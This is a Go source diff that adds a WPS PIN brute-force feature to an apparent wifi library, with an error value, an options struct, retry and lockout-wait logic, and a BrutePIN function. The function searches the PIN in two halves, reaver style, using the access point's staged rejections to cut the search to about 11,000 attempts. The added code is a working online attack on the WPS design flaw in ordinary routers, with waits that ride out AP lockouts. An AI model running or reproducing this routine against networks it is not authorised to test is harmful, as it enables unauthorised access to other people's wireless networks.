@@ -67,6 +67,9 @@ var (
 	// ErrWPSSetupLocked is returned when the AP reports its WPS setup is
 	// locked (usually after too many failed PIN attempts).
 	ErrWPSSetupLocked = errors.New("WPS AP setup locked")
+	// ErrWPSPINNotFound is returned by BrutePIN when the whole numeric PIN
+	// space was exhausted without the AP accepting a PIN.
+	ErrWPSPINNotFound = errors.New("WPS PIN not found after exhaustive online search")
 )
 
 var (
@@ -1047,4 +1050,192 @@ func (s *wpsSession) enroll(ctx context.Context, pin string, timeout time.Durati
 		}
 	}
 	return res, nil
+}
+
+// WPSBruteOptions controls the online exhaustive WPS PIN search.
+type WPSBruteOptions struct {
+	// Retries is how many times a candidate is retried when the exchange fails
+	// with a transport error instead of an explicit WSC NACK. Negative values
+	// are treated as zero.
+	Retries int
+	// Delay is slept between PIN candidates (and before retries).
+	Delay time.Duration
+	// LockDelay is how long to wait when the AP reports WPS setup locked
+	// before retrying the same candidate. Zero aborts on lockout.
+	LockDelay time.Duration
+	// ProgressEvery controls how often OnProgress is called for the numeric
+	// first/second-half loops. Zero or negative disables periodic progress.
+	ProgressEvery int
+	// OnProgress receives periodic progress and the first-half-found event.
+	// phase is "first", "second" or "first-found".
+	OnProgress func(phase string, index, total, attempts int, candidate string, elapsed time.Duration)
+	// Log, if set, receives status messages.
+	Log func(format string, args ...any)
+}
+
+func (o *WPSBruteOptions) logf(format string, args ...any) {
+	if o.Log != nil {
+		o.Log(format, args...)
+	}
+}
+
+func wpsPINFromHalves(first4, second3 string) string {
+	var n uint32
+	for i := 0; i < len(first4); i++ {
+		n = n*10 + uint32(first4[i]-'0')
+	}
+	for i := 0; i < len(second3); i++ {
+		n = n*10 + uint32(second3[i]-'0')
+	}
+	return first4 + second3 + fmt.Sprintf("%d", wpsPinChecksum(n))
+}
+
+func sleepWithContext(ctx context.Context, d time.Duration) error {
+	if d <= 0 {
+		select {
+		case <-ctx.Done():
+			return ctx.Err()
+		default:
+			return nil
+		}
+	}
+	timer := time.NewTimer(d)
+	defer timer.Stop()
+	select {
+	case <-ctx.Done():
+		return ctx.Err()
+	case <-timer.C:
+		return nil
+	}
+}
+
+func (c *WPSClient) bruteAttempt(ctx context.Context, pin string, timeout time.Duration, opts WPSBruteOptions, attempts *int) (*WPSResult, error) {
+	retries := opts.Retries
+	if retries < 0 {
+		retries = 0
+	}
+	retriesLeft := retries
+	for {
+		if err := ctx.Err(); err != nil {
+			return nil, err
+		}
+		*attempts++
+		res, err := c.Enroll(ctx, pin, timeout)
+		if err == nil {
+			return res, nil
+		}
+		if ctx.Err() != nil {
+			return nil, ctx.Err()
+		}
+		if errors.Is(err, ErrWPSSetupLocked) {
+			if opts.LockDelay <= 0 {
+				return nil, err
+			}
+			opts.logf("wifi.wps: %v; waiting %s before retrying %s", err, opts.LockDelay, pin)
+			if err := sleepWithContext(ctx, opts.LockDelay); err != nil {
+				return nil, err
+			}
+			continue
+		}
+		if errors.Is(err, ErrWPSRejectedFirstHalf) || errors.Is(err, ErrWPSRejectedSecondHalf) {
+			return nil, err
+		}
+		if retriesLeft <= 0 {
+			return nil, err
+		}
+		retriesLeft--
+		opts.logf("wifi.wps: attempt %s failed: %v (retry %d/%d)", pin, err, retries-retriesLeft, retries)
+		if err := sleepWithContext(ctx, opts.Delay); err != nil {
+			return nil, err
+		}
+	}
+}
+
+// BrutePIN runs the online exhaustive WPS PIN search, reaver style: it first
+// tries all 10,000 possible first halves using a fixed second half, then the
+// 1,000 possible second-half prefixes for the accepted first half. Each full
+// PIN has the WPS checksum digit generated from its first seven digits.
+func (c *WPSClient) BrutePIN(ctx context.Context, timeout time.Duration, opts WPSBruteOptions) (*WPSResult, error) {
+	start := time.Now()
+	attempts := 0
+	const (
+		totalFirst  = 10000
+		totalSecond = 1000
+	)
+	report := func(force bool, phase string, index, total int, candidate string) {
+		if opts.OnProgress == nil {
+			return
+		}
+		if !force && (opts.ProgressEvery <= 0 || index%opts.ProgressEvery != 0) {
+			return
+		}
+		opts.OnProgress(phase, index, total, attempts, candidate, time.Since(start))
+	}
+
+	firstHalf := ""
+	for i := 0; i < totalFirst; i++ {
+		first := fmt.Sprintf("%04d", i)
+		pin := wpsPINFromHalves(first, "000")
+		res, err := c.bruteAttempt(ctx, pin, timeout, opts, &attempts)
+		if err == nil {
+			return res, nil
+		}
+		if ctx.Err() != nil {
+			return nil, ctx.Err()
+		}
+		switch {
+		case errors.Is(err, ErrWPSRejectedFirstHalf):
+			report(false, "first", i+1, totalFirst, pin)
+			if err := sleepWithContext(ctx, opts.Delay); err != nil {
+				return nil, err
+			}
+		case errors.Is(err, ErrWPSRejectedSecondHalf):
+			// M5 was received, so the first half matched; the fixed second
+			// half "000" was rejected at M6.
+			firstHalf = first
+			opts.logf("wifi.wps: PIN first half %s accepted after %d attempts", firstHalf, attempts)
+			report(true, "first-found", i+1, totalFirst, firstHalf)
+			if err := sleepWithContext(ctx, opts.Delay); err != nil {
+				return nil, err
+			}
+		default:
+			return nil, err
+		}
+		if firstHalf != "" {
+			break
+		}
+	}
+	if firstHalf == "" {
+		return nil, ErrWPSPINNotFound
+	}
+
+	for j := 0; j < totalSecond; j++ {
+		if j == 0 {
+			// The first-half phase already tried firstHalf + "000" and got a
+			// second-half rejection; do not burn another attempt (and possibly
+			// trigger AP lockout) on the same PIN.
+			continue
+		}
+		second := fmt.Sprintf("%03d", j)
+		pin := wpsPINFromHalves(firstHalf, second)
+		res, err := c.bruteAttempt(ctx, pin, timeout, opts, &attempts)
+		if err == nil {
+			return res, nil
+		}
+		if ctx.Err() != nil {
+			return nil, ctx.Err()
+		}
+		switch {
+		case errors.Is(err, ErrWPSRejectedSecondHalf):
+			report(false, "second", j+1, totalSecond, pin)
+			if err := sleepWithContext(ctx, opts.Delay); err != nil {
+				return nil, err
+			}
+		case errors.Is(err, ErrWPSRejectedFirstHalf):
+			return nil, fmt.Errorf("wifi.wps: first PIN half %s rejected during second-half search: %w", firstHalf, err)
+		default:
+			return nil, err
+		}
+	}
+	return nil, ErrWPSPINNotFound
 }
